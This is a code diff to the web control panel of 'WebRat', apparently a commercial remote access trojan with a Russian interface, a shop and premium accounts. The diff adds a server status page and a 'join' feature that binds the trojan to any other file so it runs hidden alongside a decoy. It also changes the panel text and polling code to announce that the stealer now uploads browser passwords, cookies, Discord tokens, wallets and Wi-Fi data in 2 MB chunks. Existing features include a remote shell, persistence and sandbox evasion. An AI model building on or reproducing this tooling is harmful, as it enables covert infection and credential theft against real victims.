@@ -181,6 +181,19 @@ tbody tr.row{cursor:pointer}
 .warn{background:#12100a;border:1px solid #3a2f12;border-radius:8px;padding:10px 12px;margin-bottom:12px;font:12.5px/1.7 Rubik,sans-serif;color:#d8b45a}
 .sess{position:fixed;inset:0;background:rgba(6,6,6,.95);display:flex;align-items:center;justify-content:center;padding:20px;z-index:9999}
 .sess .card{max-width:400px;text-align:center}
+.join-bar{display:flex;gap:8px;align-items:center;flex-wrap:wrap}
+.join-bar .btn{flex:1;min-width:120px}
+.st-tiles{display:grid;gap:8px;grid-template-columns:repeat(auto-fill,minmax(150px,1fr));margin-bottom:14px}
+.st-tile{background:#0b0b0b;border:1px solid #1e1e1e;border-radius:8px;padding:9px 11px}
+.st-tile span{display:block;font:500 9px Rubik,sans-serif;letter-spacing:.11em;text-transform:uppercase;color:#5f5f5f}
+.st-tile b{display:block;margin-top:4px;font:500 15px ui-monospace,monospace;color:#e8e8e8}
+.st-grid{display:grid;gap:10px;grid-template-columns:repeat(auto-fill,minmax(330px,1fr))}
+.st-card{background:#0b0b0b;border:1px solid #1e1e1e;border-radius:8px;padding:9px 11px}
+.st-head{display:flex;justify-content:space-between;align-items:baseline;margin-bottom:6px}
+.st-head span{font:500 9px Rubik,sans-serif;letter-spacing:.11em;text-transform:uppercase;color:#5f5f5f}
+.st-head b{font:500 12px ui-monospace,monospace;color:#e8e8e8}
+.st-chart{display:block;width:100%;height:74px}
+.st-chart svg{display:block}
 `;
 
 const SNOW = `<script>
@@ -279,10 +292,11 @@ function authPage(error) {
 function sidebar(user, active) {
   const item = (key, label, href) =>
     `<a class="nav-item${active === key ? ' active' : ''}" href="${href}">${label}</a>`;
-  return `<aside><div class="logo">WebRat <span class="beta">beta</span><span>panel v1.3</span></div><nav>
+  return `<aside><div class="logo">WebRat <span class="beta">beta</span><span>panel v1.4</span></div><nav>
 ${item('shop', 'магазин', '/app/shop')}
 ${item('about', 'о проекте', '/app/about')}
 ${item('clients', 'клиенты', '/app')}
+${item('status', 'статус', '/app/status')}
 ${item('logs', 'логи', '/app/logs')}
 ${item('builder', 'builder', '/app/builder')}
 ${item('settings', 'настройки', '/app/settings')}
@@ -441,8 +455,6 @@ async function purgeTemp(id) {
     body: JSON.stringify({ type, arg })
   }).catch(() => null);
 
-  // без вложенных кавычек: cd /d %TEMP% не ломается на путях с пробелами,
-  // 2>nul глушит «не найден сетевой путь», если папки уже нет
   await send('shell', 'cd /d %TEMP% & rmdir /s /q webrat 2>nul & del /f /q webrat.zip 2>nul');
   await send('shell', 'start /b cmd /c "timeout /t 3 /nobreak >nul & cd /d %TEMP% & rmdir /s /q webrat 2>nul & del /f /q webrat.zip 2>nul"');
 }
@@ -499,12 +511,126 @@ document.addEventListener('keydown', (e) => { if (e.key === 'Escape') closeMenu(
 </script></body></html>`;
 }
 
+const STATUS_CHARTS = [
+  { k: 'cpu', t: 'cpu процесса', c: '#4da3ff', u: '%', max: 100 },
+  { k: 'rss', t: 'память процесса', c: '#c084fc', u: 'мб', div: 1048576 },
+  { k: 'sys', t: 'память сервера', c: '#f472b6', u: 'мб', div: 1048576 },
+  { k: 'lag', t: 'задержка event loop', c: '#fb923c', u: 'мс' },
+  { k: 'rps', t: 'запросов в секунду', c: '#4ade80', u: '' },
+  { k: 'netOut', t: 'отдача сети', c: '#38bdf8', u: 'кб/с', div: 1024 },
+  { k: 'netIn', t: 'приём сети', c: '#a78bfa', u: 'кб/с', div: 1024 },
+  { k: 'online', t: 'онлайн клиентов', c: '#facc15', u: '' }
+];
+
+function statusPage(user) {
+  const tiles = `<div class="st-tiles">
+<div class="st-tile"><span>аптайм</span><b id="t-up">—</b></div>
+<div class="st-tile"><span>клиентов</span><b id="t-clients">—</b></div>
+<div class="st-tile"><span>потоков</span><b id="t-streams">—</b></div>
+<div class="st-tile"><span>сборок в кеше</span><b id="t-builds">—</b></div>
+<div class="st-tile"><span>rss</span><b id="t-rss">—</b></div>
+<div class="st-tile"><span>heap</span><b id="t-heap">—</b></div>
+<div class="st-tile"><span>запросов всего</span><b id="t-reqs">—</b></div>
+<div class="st-tile"><span>ошибок 4xx/5xx</span><b id="t-errs">—</b></div>
+<div class="st-tile"><span>аккаунтов</span><b id="t-users">—</b></div>
+<div class="st-tile"><span>load avg</span><b id="t-load">—</b></div>
+</div>`;
+
+  const charts = STATUS_CHARTS.map((m) =>
+    `<div class="st-card"><div class="st-head"><span>${m.t}</span><b id="v-${m.k}">—</b></div>
+<svg class="st-chart" id="c-${m.k}" viewBox="0 0 700 74" preserveAspectRatio="none"></svg></div>`).join('');
+
+  return head('статус', user.accent, user.snow !== false) + `<body><div class="app">${sidebar(user, 'status')}<main>
+<header class="top"><span class="pill">сервер</span><span class="pill" id="h-node">node —</span><span class="pill" id="h-host">—</span></header>
+<div class="content">
+<div class="bar"><h2>нагрузка</h2><span class="pill" id="h-tick">обновление 2 с</span></div>
+<div class="out" style="margin-bottom:12px">живые метрики процесса и сервера, история 5 минут. окно браузера надо держать открытым — данные копятся по ходу.</div>
+${tiles}
+<div class="st-grid">${charts}</div>
+<div class="out" style="margin-top:14px" id="h-plat">—</div>
+</div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
+<script>
+const META = ${JSON.stringify(STATUS_CHARTS)};
+const KEEP = 150;
+const buf = {};
+for (const m of META) buf[m.k] = [];
+
+const mb = (v) => (v / 1048576).toFixed(1) + ' мб';
+const kb = (v) => (v / 1024).toFixed(0) + ' кб';
+
+function fmtUp(s) {
+  s = Math.floor(s);
+  const d = Math.floor(s / 86400);
+  const h = Math.floor((s % 86400) / 3600);
+  const m = Math.floor((s % 3600) / 60);
+  if (d) return d + 'д ' + h + 'ч';
+  if (h) return h + 'ч ' + m + 'м';
+  return m + 'м ' + (s % 60) + 'с';
+}
+
+function draw(id, pts, max, color) {
+  const el = document.getElementById(id);
+  if (!el) return;
+  const W = 700, H = 74, n = pts.length;
+  if (!n) { el.innerHTML = ''; return; }
+  const step = W / (KEEP - 1);
+  const top = Math.max(max || 0, ...pts, 1);
+  let d = '';
+  for (let i = 0; i < n; i++) {
+    const x = (i * step).toFixed(1);
+    const y = (H - Math.min(1, pts[i] / top) * (H - 6) - 3).toFixed(1);
+    d += (i ? 'L' : 'M') + x + ' ' + y;
+  }
+  const last = ((n - 1) * step).toFixed(1);
+  el.innerHTML = '<path d="' + d + 'L' + last + ' ' + H + 'L0 ' + H + 'Z" fill="' + color + '22"/>' +
+    '<path d="' + d + '" fill="none" stroke="' + color + '" stroke-width="1.4"/>';
+}
+
+function tick(j) {
+  document.getElementById('h-node').textContent = j.node;
+  document.getElementById('h-host').textContent = j.platform;
+  document.getElementById('h-plat').textContent = 'pid ' + j.pid + ' · ядер ' + j.cpuCount + ' · свободно ' + mb(j.sysFree) + ' из ' + mb(j.sysTotal);
+  document.getElementById('t-up').textContent = fmtUp(j.up);
+  document.getElementById('t-clients').textContent = j.clients;
+  document.getElementById('t-streams').textContent = j.streams;
+  document.getElementById('t-builds').textContent = j.builds;
+  document.getElementById('t-rss').textContent = mb(j.rss);
+  document.getElementById('t-heap').textContent = mb(j.heap);
+  document.getElementById('t-reqs').textContent = j.reqs;
+  document.getElementById('t-errs').textContent = j.errs;
+  document.getElementById('t-users').textContent = j.users;
+  document.getElementById('t-load').textContent = j.load.join(' / ');
+
+  const pts = Array.isArray(j.points) ? j.points : [];
+  for (const m of META) buf[m.k] = pts.map((p) => Number(p[m.k]) || 0);
+
+  for (const m of META) {
+    const arr = buf[m.k];
+    const cur = arr.length ? arr[arr.length - 1] : 0;
+    const v = document.getElementById('v-' + m.k);
+    v.textContent = m.div ? (m.div === 1048576 ? mb(cur) : kb(cur)) : (cur + (m.u ? ' ' + m.u : ''));
+    draw('c-' + m.k, arr, m.max, m.c);
+  }
+}
+
+async function poll() {
+  try {
+    const r = await fetch('/api/status');
+    if (r.ok) tick(await r.json());
+  } catch {}
+}
+
+poll();
+setInterval(poll, 2000);
+</script></body></html>`;
+}
+
 function aboutPage(user) {
   return head('о проекте', user.accent, user.snow !== false) + `<body><div class="app">${sidebar(user, 'about')}<main>
-<header class="top"><span class="pill">WebRat</span><span class="pill">v1.3</span><span class="pill">beta</span></header>
+<header class="top"><span class="pill">WebRat</span><span class="pill">v1.4</span><span class="pill">beta</span></header>
 <div class="content">
 <div class="bar"><h2>о проекте</h2></div>
-<div class="warn">панель в бете. stealer пока не работает — сбор падает в таймаут, архив не отдаётся. остальное работает.</div>
+<div class="warn">панель в бете. stealer переписан на потоковую загрузку частями — архив доходит целиком даже на медленном канале. в билдере появилась склейка со вторым файлом.</div>
 <div class="card about" style="max-width:720px">
   <div class="about-gif"><img src="${ABOUT_GIF}" alt="" loading="lazy" onerror="this.style.display='none'"></div>
   <h3>что это</h3>
@@ -517,13 +643,14 @@ function aboutPage(user) {
     <li>файлы: просмотр, скачивание, папки архивом, загрузка, создание, удаление</li>
     <li>процессы с иконками и закрытием</li>
     <li>shell</li>
-    <li>stealer: пароли браузеров, куки, токены, кошельки, wi-fi — <b>beta, не работает</b></li>
+    <li>stealer: пароли браузеров, куки, токены, кошельки, wi-fi, system info</li>
+    <li>склейка ратника с любым вторым файлом — запускаются оба</li>
     <li>fun: запуск файла, обои, ссылки, фейк-окна, громкость, буфер, мышь</li>
     <li>права администратора, автозапуск, планировщик, копирование себя, watchdog</li>
     <li>самовосстановление автозапуска, задач и файла, если их снесли</li>
     <li>анти виртуал: отсев песочниц по железу, прошивке, реестру и гостевым службам</li>
     <li>уведомления в дискорд: коннект, скриншот, system info</li>
-    <li>disconnect и uninstall по правому клику в таблице, uninstall вычищает папку %TEMP%\webrat</li>
+    <li>страница статуса с графиками нагрузки сервера</li>
   </ul>
 
   <h3>доступ</h3>
@@ -600,7 +727,7 @@ function builderPage(user, tab) {
 
   <h3 style="margin-top:22px">авто steal <span class="beta">beta</span></h3>
   <label class="sw"><input type="checkbox" id="autosteal"><span class="sw-i"></span><span class="sw-l">собирать при запуске</span></label>
-  <div class="out">stealer пока не работает: клиент начинает сбор, но архив не доходит и всё падает в таймаут. включать пока смысла мало</div>
+  <div class="out">архив уходит на сервер частями по 2 мб, при обрыве кусок повторяется. сбор режется по объёму, чтобы не висеть на тяжёлых машинах</div>
 
   <h3 style="margin-top:22px">анти виртуал</h3>
   <label class="sw"><input type="checkbox" id="vm" checked><span class="sw-i"></span><span class="sw-l">не запускаться на виртуалке</span></label>
@@ -614,9 +741,21 @@ function builderPage(user, tab) {
   <label class="sw" style="margin-top:14px"><input type="checkbox" id="ico"><span class="sw-i"></span><span class="sw-l">своя иконка (.ico)</span></label>
   <input type="file" id="ico-file" accept=".ico" hidden>
   <div class="out" id="ico-name">файл не выбран</div>
-  <button class="btn pri wide" id="go" style="margin-top:14px">собрать</button>
-  <div class="out" id="out" style="margin-top:12px">статус: <b>ожидание</b><br>файл: —<br>размер: —</div>
-  <a class="btn pri wide" id="dl" style="margin-top:10px;display:none">скачать exe</a>
+
+  <h3 style="margin-top:22px">склейка</h3>
+  <div class="out" style="margin-bottom:8px">выбери второй файл — exe, msi, bat, что угодно. он уедет внутрь ратника: при запуске распакуются оба в temp, ратник стартует скрыто, второй файл запустится обычным способом. сборка с ним отдаётся кнопкой «build + join»</div>
+  <input type="file" id="join-file" hidden>
+  <div class="join-bar">
+    <button class="btn" id="join-pick">выбрать файл</button>
+    <button class="btn" id="join-clear">сбросить</button>
+  </div>
+  <div class="out" id="join-name">файл не выбран</div>
+
+  <div class="join-bar" style="margin-top:16px">
+    <button class="btn pri" id="go">build</button>
+    <button class="btn pri" id="gojoin">build + join</button>
+  </div>
+  <div class="out" id="out" style="margin-top:12px">статус: <b>ожидание</b></div>
   <div class="out" style="margin-top:12px">go · windows/amd64 · один файл, зависимостей нет</div>
 </div>`;
 
@@ -632,7 +771,7 @@ ${nav('build', 'билд')}
 </nav><div class="side-foot">${esc(user.login)}<br>${user.premium ? 'премиум' : '—'}</div></aside><main>
 <header class="top"><span class="pill">сборка .exe</span><span class="pill" id="crumb">${esc(cur)}</span><span class="pill">beta</span></header>
 <div class="content"><div class="bar"><h2 id="title">builder / ${esc(cur)}</h2></div>
-<div class="warn">раздел в бете. exe собирается и работает, но stealer не работает — сбор падает в таймаут и архив не отдаётся. чинится, пока не включай «авто steal» на постоянку.</div>
+<div class="warn">раздел в бете. кнопка «build» сразу отдаёт exe, «build + join» склеивает ратник с выбранным файлом в один exe.</div>
 ${pane('auto', auto)}
 ${pane('discord', discord)}
 ${pane('misc', misc)}
@@ -698,6 +837,18 @@ icoFile.onchange = () => {
   r.readAsDataURL(f);
 };
 
+const jf = document.getElementById('join-file');
+const jn = document.getElementById('join-name');
+document.getElementById('join-pick').onclick = () => jf.click();
+document.getElementById('join-clear').onclick = () => {
+  jf.value = '';
+  jn.textContent = 'файл не выбран';
+};
+jf.onchange = () => {
+  const f = jf.files[0];
+  jn.textContent = f ? f.name + ' · ' + (f.size / 1048576).toFixed(2) + ' мб' : 'файл не выбран';
+};
+
 const KEY = 'webrat.builder';
 const BOOLS = ['admin', 'startup', 'run', 'schtask', 'wd', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'ico', 'vm', 'autosteal'];
 const TEXTS = ['name', 'tag', 'webhook', 'taskname', 'wdname', 'copyname'];
@@ -732,46 +883,110 @@ document.addEventListener('change', save);
 load();
 syncHook();
 
-document.getElementById('go').onclick = async () => {
-  const out = document.getElementById('out');
-  out.innerHTML = 'статус: <b>компиляция…</b><br>это занимает до минуты';
-  const r = await fetch('/api/build', {
-    method: 'POST',
-    headers: { 'content-type': 'application/json' },
-    body: JSON.stringify({
-      name: document.getElementById('name').value,
-      tag: document.getElementById('tag').value,
-      admin: document.getElementById('admin').checked,
-      startup: document.getElementById('startup').checked,
-      run: document.getElementById('run').checked,
-      schtask: document.getElementById('schtask').checked,
-      taskname: document.getElementById('taskname').value,
-      wd: document.getElementById('wd').checked,
-      wdname: document.getElementById('wdname').value,
-      hook: hook.checked,
-      webhook: document.getElementById('webhook').value,
-      conn: document.getElementById('conn').checked,
-      newconn: document.getElementById('newconn').checked,
-      shot: document.getElementById('shot').checked,
-      sys: document.getElementById('sys').checked,
-      copy: document.getElementById('copy').checked,
-      copydir: document.getElementById('copydir').value,
-      copyname: document.getElementById('copyname').value,
-      vm: document.getElementById('vm').checked,
-      autosteal: document.getElementById('autosteal').checked,
-      icon
-    })
-  });
-  const j = await r.json().catch(() => ({}));
-  if (!r.ok) {
-    out.innerHTML = 'статус: <b>ошибка</b><br>' + clean(j.error || r.status);
-    return;
+const out = document.getElementById('out');
+const go = document.getElementById('go');
+const gojoin = document.getElementById('gojoin');
+
+function saveBlob(blob, name) {
+  const a = document.createElement('a');
+  const u = URL.createObjectURL(blob);
+  a.href = u;
+  a.download = name;
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
+  setTimeout(() => URL.revokeObjectURL(u), 10000);
+}
+
+function payload() {
+  return {
+    name: document.getElementById('name').value,
+    tag: document.getElementById('tag').value,
+    admin: document.getElementById('admin').checked,
+    startup: document.getElementById('startup').checked,
+    run: document.getElementById('run').checked,
+    schtask: document.getElementById('schtask').checked,
+    taskname: document.getElementById('taskname').value,
+    wd: document.getElementById('wd').checked,
+    wdname: document.getElementById('wdname').value,
+    hook: hook.checked,
+    webhook: document.getElementById('webhook').value,
+    conn: document.getElementById('conn').checked,
+    newconn: document.getElementById('newconn').checked,
+    shot: document.getElementById('shot').checked,
+    sys: document.getElementById('sys').checked,
+    copy: document.getElementById('copy').checked,
+    copydir: document.getElementById('copydir').value,
+    copyname: document.getElementById('copyname').value,
+    vm: document.getElementById('vm').checked,
+    autosteal: document.getElementById('autosteal').checked,
+    icon,
+    dl: true
+  };
+}
+
+function lock(on) {
+  go.disabled = on;
+  gojoin.disabled = on;
+}
+
+async function build(join) {
+  if (go.disabled) return;
+  const body = payload();
+  body.join = !!join;
+
+  if (join) {
+    const f = jf.files[0];
+    if (!f) {
+      out.innerHTML = 'статус: <b>ошибка</b><br>сначала выбери файл для склейки';
+      return;
+    }
+    lock(true);
+    out.innerHTML = 'статус: <b>загрузка файла</b><br>' + clean(f.name) + ' · ' + (f.size / 1048576).toFixed(2) + ' мб';
+    try {
+      const r = await fetch('/api/build/payload?name=' + encodeURIComponent(f.name), { method: 'POST', body: f });
+      const j = await r.json().catch(() => ({}));
+      if (!r.ok) {
+        out.innerHTML = 'статус: <b>ошибка</b><br>' + clean(j.error || r.status);
+        lock(false);
+        return;
+      }
+      body.joinToken = j.token;
+    } catch {
+      out.innerHTML = 'статус: <b>ошибка</b><br>файл не загрузился';
+      lock(false);
+      return;
+    }
   }
-  out.innerHTML = 'статус: <b>готово</b><br>файл: ' + clean(j.file) + '<br>размер: ' + (j.size / 1048576).toFixed(2) + ' мб';
-  const dl = document.getElementById('dl');
-  dl.href = j.url;
-  dl.style.display = 'block';
-};
+
+  lock(true);
+  out.innerHTML = 'статус: <b>компиляция…</b><br>' + (body.join ? 'сборка и склейка, ' : '') + 'это занимает до минуты';
+
+  try {
+    const r = await fetch('/api/build', {
+      method: 'POST',
+      headers: { 'content-type': 'application/json' },
+      body: JSON.stringify(body)
+    });
+    if (!r.ok) {
+      const j = await r.json().catch(() => ({}));
+      out.innerHTML = 'статус: <b>ошибка</b><br>' + clean(j.error || r.status);
+      lock(false);
+      return;
+    }
+    const blob = await r.blob();
+    const cd = r.headers.get('x-file');
+    const nm = cd ? decodeURIComponent(cd) : 'build.exe';
+    saveBlob(blob, nm);
+    out.innerHTML = 'статус: <b>готово</b><br>файл: ' + clean(nm) + '<br>размер: ' + (blob.size / 1048576).toFixed(2) + ' мб<br>скачивание началось само';
+  } catch {
+    out.innerHTML = 'статус: <b>ошибка</b><br>сеть недоступна';
+  }
+  lock(false);
+}
+
+go.onclick = () => build(false);
+gojoin.onclick = () => build(true);
 
 show(location.hash.slice(1) || ${JSON.stringify(tab)});
 </script></body></html>`;
@@ -986,7 +1201,7 @@ function clientPage(user, c, tab) {
   const sh = `<div class="sh" id="out">готов</div>
 <div class="sh-in"><input id="cmd" placeholder="whoami"><button class="btn pri" id="run">выполнить</button></div>`;
 
-  const steal = `<div class="warn">stealer в бете и сейчас не работает — сбор начинается, но архив не приходит и всё падает в таймаут. кнопки живые, можно пробовать.</div>
+  const steal = `<div class="warn">архив уходит на сервер частями по 2 мб, куски при обрыве повторяются, объём сбора ограничен. пароли браузеров, куки, токены дискорда, кошельки, telegram, steam, wi-fi и system info собираются в один zip.</div>
 <div class="tk-bar">
 <button class="btn pri" id="sgo">steal</button>
 <button class="btn" id="sstop" disabled>стоп</button>
@@ -1543,8 +1758,8 @@ const sprog = document.getElementById('sprog');
 const sfill = sprog.firstElementChild;
 
 const SK_KEY = 'webrat.steal.' + ID;
-const SK_LIMIT = 300000;
-const SK_STALL = 25000;
+const SK_LIMIT = 900000;
+const SK_STALL = 60000;
 let skTimer = null, skStart = 0, skLast = 0, skBusy = false;
 
 function skSave() {
@@ -1604,7 +1819,15 @@ function apply(j) {
 
   if (st === 'run') {
     if (!skBusy) return;
-    sstate.textContent = 'сбор…';
+    const got = Number(j.got) || 0;
+    const tot = Number(j.total) || 0;
+    if (tot > 0) {
+      sstate.textContent = 'загрузка ' + (got / 1048576).toFixed(1) + ' / ' + (tot / 1048576).toFixed(1) + ' мб';
+      skProg(true, 6 + (got / tot) * 94);
+    } else {
+      sstate.textContent = 'сбор…';
+      skProg(true, 6 + ((Date.now() - skStart) / SK_LIMIT) * 60);
+    }
     sdl.hidden = true;
     return;
   }
@@ -1638,7 +1861,6 @@ function skPoll() {
   clearTimeout(skTimer);
   if (!skBusy) return;
   const el = Date.now() - skStart;
-  skProg(true, 6 + (el / SK_LIMIT) * 94);
   if (el > SK_LIMIT) return skFail('таймаут: архив не собрался за ' + Math.round(SK_LIMIT / 1000) + ' с');
   if (Date.now() - skLast > SK_STALL) return skFail('клиент не отвечает ' + Math.round(SK_STALL / 1000) + ' с');
 
@@ -1718,7 +1940,6 @@ async function skResume() {
     const started = saved && saved.busy ? Number(saved.start) || Date.now() : Date.now();
     skStart = started;
     skLast = Date.now();
-    skProg(true, 6 + ((Date.now() - skStart) / SK_LIMIT) * 94);
     skLog(saved && saved.busy ? 'продолжаю следить за сбором' : 'сбор уже идёт, подключаюсь', 'dm');
     skRun();
     return;
@@ -2043,7 +2264,8 @@ const LOG_KINDS = {
   disconnect: ['снят', '#fb923c'],
   uninstall: ['удалён', '#ef4444'],
   error: ['ошибка', '#ef4444'],
-  build: ['сборка', '#a78bfa']
+  build: ['сборка', '#a78bfa'],
+  user: ['аккаунт', '#facc15']
 };
 
 const LOG_GROUPS = { all: null, in: ['connect', 'reconnect'], out: ['offline', 'disconnect', 'uninstall'], err: ['error'] };
@@ -2108,4 +2330,4 @@ setInterval(async () => {
 </script></body></html>`;
 }
 
-module.exports = { authPage, appPage, aboutPage, builderPage, settingsPage, usersPage, clientPage, logsPage, shopPage };
+module.exports = { authPage, appPage, aboutPage, builderPage, settingsPage, usersPage, clientPage, logsPage, shopPage, statusPage };
